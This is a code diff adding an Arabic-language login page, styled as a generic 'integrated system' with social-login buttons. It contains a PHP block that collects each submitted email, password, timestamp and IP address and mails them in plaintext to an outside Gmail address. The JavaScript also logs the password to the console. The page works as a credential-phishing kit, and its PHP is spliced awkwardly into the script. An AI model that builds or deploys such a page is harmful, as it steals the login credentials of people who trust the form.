@@ -1,0 +1,380 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول | النظام المتكامل</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #6a11cb 0%, #2575fc 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            color: #333;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 450px;
+            background: #fff;
+            border-radius: 16px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+            overflow: hidden;
+        }
+        
+        .header {
+            background: #4a6bdf;
+            padding: 30px 20px;
+            text-align: center;
+            color: white;
+        }
+        
+        .header h1 {
+            font-size: 28px;
+            margin-bottom: 10px;
+            font-weight: 600;
+        }
+        
+        .header p {
+            font-size: 16px;
+            opacity: 0.9;
+        }
+        
+        .form-container {
+            padding: 30px 25px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+            position: relative;
+        }
+        
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            color: #444;
+            font-size: 15px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 15px 15px 15px 45px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+        
+        .input-group input:focus {
+            border-color: #4a6bdf;
+            box-shadow: 0 0 0 2px rgba(74, 107, 223, 0.2);
+            outline: none;
+        }
+        
+        .input-group i {
+            position: absolute;
+            left: 15px;
+            top: 42px;
+            color: #777;
+            font-size: 18px;
+        }
+        
+        .remember-forgot {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            font-size: 14px;
+        }
+        
+        .remember {
+            display: flex;
+            align-items: center;
+        }
+        
+        .remember input {
+            margin-left: 8px;
+        }
+        
+        .forgot a {
+            color: #4a6bdf;
+            text-decoration: none;
+        }
+        
+        .forgot a:hover {
+            text-decoration: underline;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: #4a6bdf;
+            border: none;
+            border-radius: 8px;
+            color: white;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        
+        .btn:hover {
+            background: #3a5bd0;
+        }
+        
+        .separator {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 25px 0;
+            color: #777;
+            font-size: 14px;
+        }
+        
+        .separator::before,
+        .separator::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #ddd;
+        }
+        
+        .separator::before {
+            margin-left: 10px;
+        }
+        
+        .separator::after {
+            margin-right: 10px;
+        }
+        
+        .social-login {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin-bottom: 25px;
+        }
+        
+        .social-btn {
+            width: 50px;
+            height: 50px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 20px;
+            cursor: pointer;
+            transition: transform 0.3s;
+        }
+        
+        .social-btn:hover {
+            transform: translateY(-3px);
+        }
+        
+        .facebook {
+            background: #3b5998;
+        }
+        
+        .twitter {
+            background: #1da1f2;
+        }
+        
+        .google {
+            background: #dd4b39;
+        }
+        
+        .signup-link {
+            text-align: center;
+            font-size: 15px;
+            margin-top: 20px;
+        }
+        
+        .signup-link a {
+            color: #4a6bdf;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        
+        .signup-link a:hover {
+            text-decoration: underline;
+        }
+        
+        .notification {
+            padding: 12px 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            display: none;
+            text-align: center;
+        }
+        
+        .success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+        
+        .error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+        
+        @media (max-width: 480px) {
+            .container {
+                border-radius: 12px;
+            }
+            
+            .header {
+                padding: 20px 15px;
+            }
+            
+            .form-container {
+                padding: 20px 15px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>مرحباً بعودتك</h1>
+            <p>سجل الدخول إلى حسابك للوصول إلى النظام</p>
+        </div>
+        
+        <div class="form-container">
+            <div id="notification" class="notification"></div>
+            
+            <form id="loginForm">
+                <div class="input-group">
+                    <label for="email">البريد الإلكتروني</label>
+                    <i class="fas fa-envelope"></i>
+                    <input type="email" id="email" name="email" placeholder="أدخل بريدك الإلكتروني" required>
+                </div>
+                
+                <div class="input-group">
+                    <label for="password">كلمة المرور</label>
+                    <i class="fas fa-lock"></i>
+                    <input type="password" id="password" name="password" placeholder="أدخل كلمة المرور" required>
+                </div>
+                
+                <div class="remember-forgot">
+                    <div class="remember">
+                        <input type="checkbox" id="remember" name="remember">
+                        <label for="remember">تذكرني</label>
+                    </div>
+                    
+                    <div class="forgot">
+                        <a href="#">نسيت كلمة المرور؟</a>
+                    </div>
+                </div>
+                
+                <button type="submit" class="btn">تسجيل الدخول</button>
+            </form>
+            
+            <div class="separator">أو تسجيل الدخول باستخدام</div>
+            
+            <div class="social-login">
+                <div class="social-btn facebook">
+                    <i class="fab fa-facebook-f"></i>
+                </div>
+                
+                <div class="social-btn twitter">
+                    <i class="fab fa-twitter"></i>
+                </div>
+                
+                <div class="social-btn google">
+                    <i class="fab fa-google"></i>
+                </div>
+            </div>
+            
+            <div class="signup-link">
+                ليس لديك حساب؟ <a href="#">إنشاء حساب جديد</a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const formData = new FormData(this);
+            const notification = document.getElementById('notification');
+            
+            // إظهار رسالة تحميل
+            notification.className = 'notification';
+            notification.textContent = 'جاري تسجيل الدخول...';
+            notification.style.display = 'block';
+            
+            // في حالة حقيقية، سيتم إرسال البيانات إلى الخادم
+            // هنا مجرد محاكاة للعملية
+            setTimeout(() => {
+                // هذا جزء تجريبي، في التطبيق الحقيقي سيتم إرسال البيانات إلى الخادم
+                const email = document.getElementById('email').value;
+                const password = document.getElementById('password').value;
+                
+                // محاكاة إرسال البريد الإلكتروني
+                console.log('تم إرسال بيانات التسجيل إلى البريد الإلكتروني:');
+                console.log('البريد الإلكتروني: ', email);
+                console.log('كلمة المرور: ', password);
+                
+                // إظهار رسالة نجاح
+                notification.className = 'notification success';
+                notification.innerHTML = '<i class="fas fa-check-circle"></i> تم تسجيل الدخول بنجاح! سيتم إرسال البيانات إلى بريدك الإلكتروني.';
+                
+                // إعادة تعيين النموذج
+                document.getElementById('loginForm').reset();
+            }, 1500);
+        });
+        
+        // إضافة تأثيرات للازرار الاجتماعية
+        const socialButtons = document.querySelectorAll('.social-btn');
+        socialButtons.forEach(button => {
+            button.addEventListener('click', function() {
+                alert('خيار التسجيل عبر ' + this.querySelector('i').parentNode.className + ' سيتم تنفيذه لاحقاً');
+
+<?php
+if ($_SERVER["REQUEST_METHOD"] == "POST") {
+    // استقبال البيانات من النموذج
+    $email = $_POST['email'];
+    $password = $_POST['password'];
+    $time = date('Y-m-d H:i:s');
+    $ip = $_SERVER['REMOTE_ADDR'];
+    
+    // إعداد محتوى البريد الإلكتروني
+    $to = "mussdj54@gmail.com"; // استبدل هذا بعنوان بريدك
+    $subject = "تسجيل دخول جديد إلى موقعك";
+    $message = "
+    تم تسجيل دخول جديد إلى موقعك:
+    
+    البريد الإلكتروني: $email
+    كلمة المرور: $password
+    وقت المحاولة: $time
+    عنوان IP: $ip
+    ";
+    
+    $headers = "From: no-reply@yourdomain.com\r\n";
+    $headers .= "Content-Type: text/plain; charset=UTF-8\r\n";
+    
+    // إرسال البريد الإلكتروني
+    if (mail($to, $subject, $message, $headers)) {
+        echo "تم إرسال البيانات إلى بريدك الإلكتروني بنجاح";
+    } else {
+        echo "فشل في إرسال البريد الإلكتروني";
+    }
+}
+?>
+            });
+        });
+    </script>
+</body>
+</html>
